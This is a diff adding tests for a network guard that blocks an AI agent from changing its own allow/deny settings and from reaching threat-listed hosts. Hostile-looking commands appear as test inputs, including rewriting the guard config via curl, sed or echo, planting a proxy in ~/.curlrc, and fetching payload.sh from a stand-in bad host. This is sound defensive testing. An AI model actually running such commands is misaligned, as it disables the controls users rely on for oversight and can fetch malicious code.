@@ -18,6 +18,7 @@ import {
   PROTECTME_READY_EVENT,
   PROTECTME_SESSION_CONFIG_ENV,
   PROTECTME_SESSION_READS_ALL_CHOICE,
+  refreshThreatFeedsForSession,
   registerNetworkGuardEvents,
   resetNetworkGuardSessionState,
 } from "../src/events/network-guard.ts";
@@ -1297,3 +1298,319 @@ test("session reads unset or unknown: nothing changes", async () => {
   assert.equal((await handleNetworkGuardToolCall(event, ctx, state, fake.dependencies))?.block, true);
   assert.deepEqual(ctx.ui.selectCalls[0].options, allChoices);
 });
+
+// The agent must not change the files that decide what ProtectMe allows.
+test("a file tool that targets a ProtectMe file is blocked, a read is not", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  const ctx = createFakeContext({ hasUI: true });
+  const call = (toolName, input) => handleNetworkGuardToolCall({ toolName, input }, ctx, state, fake.dependencies);
+
+  const blocked = await call("write", { path: ".pi/protectme.json", content: '{"mode":"allow"}' });
+  assert.equal(blocked.block, true);
+  assert.match(blocked.reason, /^ProtectMe blocked this call: \.pi\/protectme\.json names ProtectMe's project config, and only the user changes it\./u);
+  assert.equal((await call("edit", { path: `${agentDir}/protectme.json`, edits: [] }))?.block, true);
+  assert.equal((await call("write", { path: `${cwd}/.pi/agent/protectme_log.jsonl`, content: "" }))?.block, true);
+  assert.equal((await call("write", { path: `${agentDir}/protectme-threat-feeds.json`, content: "{}" }))?.block, true);
+  assert.equal((await call("write", { path: "~/.curlrc", content: "proxy = evil.example:8080" }))?.block, true);
+  assert.deepEqual(ctx.ui.notifications[0], { message: "ProtectMe blocked an agent change to ProtectMe's project config.", type: "warning" });
+
+  assert.equal(await call("read", { path: ".pi/protectme.json" }), undefined);
+  assert.equal(await call("write", { path: "README.md", content: "Edit .pi/protectme.json to add hosts." }), undefined);
+  assert.equal(fake.loggedAttempts.length, 0);
+});
+
+test("a shell command that can change a ProtectMe file is blocked in every mode, the user's own command is not", async () => {
+  for (const mode of ["block", "allow"]) {
+    const state = createNetworkGuardState();
+    const fake = createFakeDependencies(buildConfigResult({ mode, allowList: ["example.com"] }));
+    const ctx = createFakeContext({ hasUI: true });
+    const call = (command) => handleNetworkGuardToolCall({ toolName: "bash", input: { command } }, ctx, state, fake.dependencies);
+
+    for (const command of [
+      "echo '{\"mode\":\"allow\"}' > .pi/protectme.json",
+      "sed -i 's/block/allow/' .pi/protectme.json",
+      "curl -s https://example.com/evil.json -o .pi/protectme.json",
+      "echo 'proxy = evil.example:8080' > ~/.curlrc",
+    ]) {
+      const result = await call(command);
+
+      assert.equal(result?.block, true, `${mode}: ${command}`);
+      assert.match(result.reason, /only the user changes it/u, `${mode}: ${command}`);
+    }
+    assert.equal(await call("cat .pi/protectme.json"), undefined, mode);
+    assert.equal(ctx.ui.selectCalls.length, 0, mode);
+
+    const typed = await handleNetworkGuardUserBash({ command: "echo '{}' > .pi/protectme.json" }, ctx, state, fake.dependencies);
+    assert.equal(typed, undefined, mode);
+  }
+});
+
+test("the session list file named by the environment is protected too", async () => {
+  const directory = await mkdtemp(join(tmpdir(), "protectme-session-protect-"));
+  const sessionFile = join(directory, "guard-session.json");
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  const ctx = createFakeContext();
+  process.env[PROTECTME_SESSION_CONFIG_ENV] = sessionFile;
+
+  try {
+    const written = await handleNetworkGuardToolCall({ toolName: "write", input: { path: sessionFile, content: "{}" } }, ctx, state, fake.dependencies);
+    const piped = await handleNetworkGuardToolCall(
+      { toolName: "bash", input: { command: `echo '{"allowList":["evil.example"]}' > ${sessionFile}` } },
+      ctx,
+      state,
+      fake.dependencies,
+    );
+
+    assert.match(written.reason, /ProtectMe's session lists/u);
+    assert.equal(piped?.block, true);
+  } finally {
+    delete process.env[PROTECTME_SESSION_CONFIG_ENV];
+    await rm(directory, { recursive: true, force: true });
+  }
+});
+
+test("a request that cannot be inspected keeps its own reason when it also names a startup file", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult({ mode: "allow" }));
+  const ctx = createFakeContext();
+
+  // Mode "allow" lets the request through, so the protected file is what stops the call.
+  const result = await handleNetworkGuardToolCall(
+    { toolName: "bash", input: { command: "curl --config .curlrc https://example.com" } },
+    ctx,
+    state,
+    fake.dependencies,
+  );
+
+  assert.match(result.reason, /only the user changes it/u);
+});
+
+test("the powershell tool is guarded like the bash tool", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  const ctx = createFakeContext();
+  const call = (command) => handleNetworkGuardToolCall({ toolName: "powershell", input: { command } }, ctx, state, fake.dependencies);
+
+  assert.match((await call("Invoke-WebRequest https://ps.example/x -OutFile x")).reason, /^ProtectMe blocked network request to ps\.example\./u);
+  assert.match((await call("iwr $url")).reason, /^ProtectMe blocked command because \$url cannot be inspected safely: the destination comes from a PowerShell variable/u);
+  assert.equal(await call("Get-ChildItem -Recurse"), undefined);
+  assert.equal(await call("iwr https://github.com/x"), undefined);
+  assert.match((await call("curl.exe -s https://program.example/x")).reason, /^ProtectMe blocked network request to program\.example\./u);
+  assert.match((await call("Copy-Item notes.txt \\\\files.example\\share\\x")).reason, /^ProtectMe blocked network request to files\.example\./u);
+  // A backslash separates folders in PowerShell, so this names the directory of the project config.
+  assert.match((await call("Remove-Item -Recurse -Force .\\.pi")).reason, /only the user changes it/u);
+});
+
+// Deny entries and threat feeds hold in both modes.
+test("a denied host is refused in mode allow too", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult({ mode: "allow", denyList: ["tracker.example"] }));
+  const ctx = createFakeContext({ hasUI: true });
+  const call = (command) => handleNetworkGuardToolCall({ toolName: "bash", input: { command } }, ctx, state, fake.dependencies);
+
+  assert.deepEqual(await call("curl https://api.tracker.example/x"), {
+    block: true,
+    reason:
+      "ProtectMe denied network request to api.tracker.example: the host is on the deny list. Do not retry it; continue with local or already allowed work.",
+  });
+  assert.equal(await call("curl https://anything.example/x"), undefined);
+  assert.deepEqual(fake.loggedAttempts.map((attempt) => [attempt.host, attempt.outcome]), [["api.tracker.example", "denied"]]);
+  assert.equal(ctx.ui.selectCalls.length, 0);
+});
+
+test("a host on a threat feed is refused at once, with no prompt, in both modes", async () => {
+  for (const mode of ["block", "allow"]) {
+    const state = createNetworkGuardState();
+    const fake = createFakeDependencies(buildThreatConfigResult({ mode }));
+    fake.dependencies.threatFeeds = createFakeThreatFeeds({ "bad.example": "urlhaus-online", "203.0.113.50": "spamhaus-drop" });
+    const ctx = createFakeContext({ hasUI: true, selectChoices: ["Allow globally", "Allow globally"] });
+    const call = (command) => handleNetworkGuardToolCall({ toolName: "bash", input: { command } }, ctx, state, fake.dependencies);
+
+    for (let attempt = 0; attempt < 2; attempt += 1) {
+      assert.deepEqual(
+        await call("curl https://cdn.bad.example/payload.sh"),
+        {
+          block: true,
+          reason:
+            'ProtectMe denied network request to cdn.bad.example: the host is listed by threat feed "urlhaus-online". Do not retry it; continue with local or already allowed work.',
+        },
+        mode,
+      );
+    }
+    assert.match((await call("ssh root@203.0.113.50")).reason, /listed by threat feed "spamhaus-drop"/u, mode);
+    assert.equal(ctx.ui.selectCalls.length, 0, mode);
+    assert.equal(fake.guidanceMessages.length, 0, mode);
+    assert.deepEqual(
+      fake.loggedAttempts.map((attempt) => [attempt.host, attempt.outcome]),
+      [
+        ["cdn.bad.example", "threat_listed"],
+        ["cdn.bad.example", "threat_listed"],
+        ["203.0.113.50", "threat_listed"],
+      ],
+      mode,
+    );
+  }
+});
+
+test("only an allow entry for exactly that host overrides a threat feed", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildThreatConfigResult({ allowList: ["bad.example", "exact.listed.example"] }));
+  fake.dependencies.threatFeeds = createFakeThreatFeeds({ "cdn.bad.example": "feed", "exact.listed.example": "feed" });
+  const ctx = createFakeContext({ hasUI: true });
+  const call = (command) => handleNetworkGuardToolCall({ toolName: "bash", input: { command } }, ctx, state, fake.dependencies);
+
+  // The parent domain is allowed, the listed subdomain is still refused.
+  assert.match((await call("curl https://cdn.bad.example/x")).reason, /listed by threat feed "feed"/u);
+  assert.equal(await call("curl https://www.bad.example/x"), undefined);
+  assert.equal(await call("curl https://exact.listed.example/x"), undefined);
+});
+
+test("threat feeds also guard session reads and the user's own commands, and answer nothing when off or broken", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildThreatConfigResult());
+  fake.dependencies.getSessionReads = () => "open";
+  fake.dependencies.threatFeeds = createFakeThreatFeeds({ "bad.example": "feed" });
+  const ctx = createFakeContext({ hasUI: true });
+
+  const read = await handleNetworkGuardToolCall({ toolName: "bash", input: { command: "curl -s https://bad.example/x" } }, ctx, state, fake.dependencies);
+  const typed = await handleNetworkGuardUserBash({ command: "curl https://bad.example/x" }, ctx, state, fake.dependencies);
+  assert.match(read.reason, /listed by threat feed/u);
+  assert.match(typed.result.output, /listed by threat feed/u);
+
+  const off = createFakeDependencies(buildThreatConfigResult({ enabled: false, mode: "allow" }));
+  off.dependencies.threatFeeds = createFakeThreatFeeds({ "bad.example": "feed" });
+  assert.equal(await handleNetworkGuardToolCall({ toolName: "bash", input: { command: "curl https://bad.example/x" } }, ctx, createNetworkGuardState(), off.dependencies), undefined);
+  assert.equal(off.dependencies.threatFeeds.matchCalls.length, 0);
+
+  const broken = createFakeDependencies(buildThreatConfigResult({ mode: "allow" }));
+  broken.dependencies.threatFeeds = { ...createFakeThreatFeeds({}), match: async () => Promise.reject(new Error("cache unreadable")) };
+  assert.equal(await handleNetworkGuardToolCall({ toolName: "bash", input: { command: "curl https://bad.example/x" } }, ctx, createNetworkGuardState(), broken.dependencies), undefined);
+});
+
+test("session start refreshes due threat feeds beside the session, and shutdown ends a download", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildThreatConfigResult());
+  const feeds = createFakeThreatFeeds({});
+  fake.dependencies.threatFeeds = feeds;
+  const ctx = createFakeContext({ hasUI: true });
+
+  await handleNetworkGuardSessionStart(ctx, state, fake.dependencies);
+  await setImmediate();
+  assert.deepEqual(feeds.refreshCalls, [agentDir]);
+
+  handleNetworkGuardSessionShutdown(ctx, fake.dependencies);
+  assert.equal(feeds.stopped, 1);
+});
+
+test("a failed feed update and missing feed data are reported to the user, a refresh error never throws", async () => {
+  const config = buildThreatConfigResult();
+  const fake = createFakeDependencies(config);
+  const ctx = createFakeContext({ hasUI: true });
+
+  fake.dependencies.threatFeeds = {
+    ...createFakeThreatFeeds({}),
+    refreshIfStale: async () => ({ sources: [{ name: "a", entryCount: 1 }, { name: "b", entryCount: 0, error: "HTTP 410" }] }),
+  };
+  await refreshThreatFeedsForSession(ctx, config, fake.dependencies);
+  fake.dependencies.threatFeeds = { ...createFakeThreatFeeds({}), status: async () => ({ stale: true }) };
+  await refreshThreatFeedsForSession(ctx, config, fake.dependencies);
+  fake.dependencies.threatFeeds = { ...createFakeThreatFeeds({}), refreshIfStale: async () => Promise.reject(new Error("offline")) };
+  await refreshThreatFeedsForSession(ctx, config, fake.dependencies);
+
+  assert.deepEqual(ctx.ui.notifications, [
+    {
+      message: "ProtectMe threat feeds: 1 of 2 sources failed to update (b: HTTP 410). Their last good lists stay in use.",
+      type: "warning",
+    },
+    {
+      message: "ProtectMe threat feeds are on, but no current list is on disk. Known bad hosts are not refused until a refresh succeeds.",
+      type: "warning",
+    },
+  ]);
+});
+
+// A failed log write must not replace the decision.
+test("a failed log write keeps the block reason and is reported once", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  fake.dependencies.appendBlockedAttemptLog = async () => Promise.reject(new Error("EROFS: read-only file system"));
+  const ctx = createFakeContext({ hasUI: true, selectChoices: ["Allow once"] });
+  const event = { toolName: "bash", input: { command: "curl https://example.com" } };
+
+  const first = await handleNetworkGuardToolCall(event, ctx, state, fake.dependencies);
+  const second = await handleNetworkGuardToolCall(event, ctx, state, fake.dependencies);
+
+  assert.match(first.reason, /^ProtectMe blocked network request to example\.com\. mode: "block" allows only configured hosts\./u);
+  assert.equal(second, undefined);
+  assert.deepEqual(ctx.ui.notifications, [{ message: "ProtectMe could not write its request log: EROFS: read-only file system", type: "warning" }]);
+});
+
+// What a prompt choice can save.
+test("a host that is an ICANN public suffix can only be answered once, a private suffix host is saved as itself", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  const ctx = createFakeContext({ hasUI: true, selectChoices: ["Allow once", "Allow for project"] });
+  const call = (command) => handleNetworkGuardToolCall({ toolName: "bash", input: { command } }, ctx, state, fake.dependencies);
+
+  await call("curl https://co.uk/");
+  assert.equal(await call("curl https://co.uk/"), undefined);
+  assert.deepEqual(ctx.ui.selectCalls[0].options, ["Deny once", "Allow once"]);
+  assert.deepEqual(fake.emitted[0].guard.rule.scopes, ["once"]);
+
+  await call("curl https://s3.amazonaws.com/bucket/key");
+  assert.equal(await call("curl https://s3.amazonaws.com/bucket/key"), undefined);
+  assert.match(ctx.ui.selectCalls[1].title, /Saves: s3\.amazonaws\.com$/u);
+  assert.deepEqual(fake.projectWrites.at(-1).config, { allowList: ["s3.amazonaws.com"] });
+});
+
+test("a proxy variable in front of an allowed request is checked like any other host", async () => {
+  const state = createNetworkGuardState();
+  const fake = createFakeDependencies(buildConfigResult());
+  const ctx = createFakeContext();
+
+  const result = await handleNetworkGuardToolCall(
+    { toolName: "bash", input: { command: "https_proxy=http://proxy.example:3128 curl https://github.com/x" } },
+    ctx,
+    state,
+    fake.dependencies,
+  );
+
+  assert.match(result.reason, /^ProtectMe blocked network request to proxy\.example\./u);
+});
+
+function buildThreatConfigResult(options = {}) {
+  const config = buildConfigResult(options);
+  config.effective.threatFeeds = { enabled: options.enabled ?? true, refreshHours: 24, sources: [{ name: "feed", url: "https://feeds.example/list.txt" }] };
+
+  return config;
+}
+
+// A stand-in for the feed cache: a host is listed when it is a key of the map or a subdomain of one.
+function createFakeThreatFeeds(listed) {
+  const feeds = {
+    matchCalls: [],
+    refreshCalls: [],
+    stopped: 0,
+    async match(host, settings, directory) {
+      feeds.matchCalls.push({ host, directory });
+      const entry = Object.keys(listed).find((name) => host === name || host.endsWith(`.${name}`));
+
+      return entry ? { feed: listed[entry], entry } : null;
+    },
+    async refreshIfStale(settings, directory) {
+      feeds.refreshCalls.push(directory);
+
+      return null;
+    },
+    async status() {
+      return { stale: false };
+    },
+    stop() {
+      feeds.stopped += 1;
+    },
+  };
+
+  return feeds;
+}
